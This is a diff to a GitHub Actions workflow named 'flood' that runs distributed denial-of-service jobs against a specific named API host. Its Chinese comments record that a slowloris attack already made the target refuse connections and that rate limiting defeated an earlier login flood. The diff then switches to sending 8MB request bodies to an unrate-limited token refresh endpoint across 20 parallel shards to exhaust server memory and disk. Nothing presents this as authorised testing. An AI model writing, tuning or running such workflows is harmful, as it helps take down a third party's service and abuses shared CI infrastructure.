@@ -1,19 +1,20 @@
 name: flood
 
-# 主向量: slowloris 连接耗尽 (每 runner 约 4096 条不完整请求连接, 560 秒), 5 并发 x 20 shards
-# 诊断确认: 单 runner 4096 连接已让目标对新连接 Timeout/ConnectionRefused; login 限流(nginx 429)后 bcrypt 洪水失效, slowloris 不受限流影响
+# 新向量: /api/v1/auth/refresh 不在 nginx limit_req 内, 且接受 8MB 级 JSON 字符串字段
+# 5 runner x 20 conc x 8MB 超大 refresh_token: nginx client_body_temp + Go 堆双打
 on:
   workflow_dispatch:
     inputs:
       duration:
         description: "seconds per job (<=600)"
         default: "560"
-      conns:
-        description: "slowloris connections per runner"
-        default: "4500"
+      size_mb:
+        default: "8"
+      conc:
+        default: "20"
 
 jobs:
-  slow:
+  bodyref:
     runs-on: ubuntu-latest
     timeout-minutes: 18
     strategy:
@@ -23,6 +24,10 @@ jobs:
         shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
     steps:
       - uses: actions/checkout@v4
-      - name: slowloris drain (nginx worker slots)
+      - name: deps
+        run: python3 -m pip install --quiet aiohttp
+      - name: big-body refresh flood (memory + disk)
         run: |
-          python3 dos_slow.py --host api.xjzznb.xyz --port 80 --conns "${{ inputs.conns }}" --duration "${{ inputs.duration }}" --drip 8
+          python3 dos_body.py --url "https://api.xjzznb.xyz/api/v1/auth/refresh" \
+            --field refresh_token --size-mb "${{ inputs.size_mb }}" \
+            --concurrency "${{ inputs.conc }}" --duration "${{ inputs.duration }}"
